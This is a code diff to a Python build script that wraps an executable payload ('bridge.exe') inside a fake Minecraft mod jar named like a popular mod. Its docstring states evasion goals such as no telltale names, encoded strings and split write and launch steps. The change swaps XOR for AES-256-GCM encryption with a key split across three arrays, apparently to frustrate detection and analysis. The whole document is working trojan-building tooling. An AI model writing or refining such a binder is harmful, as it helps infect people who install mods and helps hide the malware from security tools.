@@ -10,14 +10,15 @@ Two modes:
 The loader is generated per build from a multi-class template:
   - package/class names derived from the mod id (no telltale names),
   - the bridge payload stored as encoded text chunks inside a class (no
-    opaque binary asset), XOR key fresh per build,
+    opaque binary asset), AES-256-GCM with a fresh key per build split
+    across three arrays and a random nonce prefixed to the ciphertext,
   - write and process start live in separate classes,
   - short strings stored encoded.
 
 Usage:
   make_jar_binder.py --name "Sodium-0.5.8.jar" --bridge bridge.exe \
-      --template src/jar_binder/ModEntry.java.tmpl \
-      --stubs src/jar_binder/stubs \
+      --template src/binder/jar/ModEntry.java.tmpl \
+      --stubs src/binder/jar/stubs \
       --work build/jar --out out/binders/Sodium-0.5.8.jar [--decoy mod.jar]
 """
 
@@ -29,6 +30,8 @@ import re
 import subprocess
 import sys
 import zipfile
+
+from cryptography.hazmat.primitives.ciphers.aead import AESGCM
 
 STR_MASK = 0x2A
 CHUNK_CHARS = 30000   # worst case 2 bytes/char in the constant pool (< 65535)
@@ -166,14 +169,17 @@ def main():
     entry = f"{pkg}.Bootstrap"
     pkg_path = pkg.replace(".", "/")
 
-    # Fresh random key per build: K1[i] ^ K2[i] == key[i].
-    key = bytes(random.randrange(256) for _ in range(16))
-    mask = bytes(random.randrange(256) for _ in range(len(key)))
-    k1 = bytes(a ^ b for a, b in zip(key, mask))
+    # Fresh 256-bit key per build, split three ways: K1 ^ K2 ^ K3 == key.
+    # No single array is the key; only the running loader holds it whole.
+    key = bytes(random.randrange(256) for _ in range(32))
+    k1 = bytes(random.randrange(256) for _ in range(32))
+    k2 = bytes(random.randrange(256) for _ in range(32))
+    k3 = bytes(a ^ b ^ c for a, b, c in zip(key, k1, k2))
 
     with open(args.bridge, "rb") as f:
         bridge = f.read()
-    payload = bytes(b ^ key[i % len(key)] for i, b in enumerate(bridge))
+    nonce = bytes(random.randrange(256) for _ in range(12))
+    payload = nonce + AESGCM(key).encrypt(nonce, bridge, None)
     chunks = [octal_literal(payload[i:i + CHUNK_CHARS])
               for i in range(0, len(payload), CHUNK_CHARS)]
 
@@ -182,7 +188,8 @@ def main():
         "__PACKAGE__": pkg,
         "__MODID__": modid,
         "__KEY1__": hx_list(list(k1)),
-        "__KEY2__": hx_list(list(mask)),
+        "__KEY2__": hx_list(list(k2)),
+        "__KEY3__": hx_list(list(k3)),
         "__T1__": ints_of("LOCALAPPDATA"),
         "__T2__": ints_of("user.home"),
         "__T3__": ints_of("jinput-cache-"),
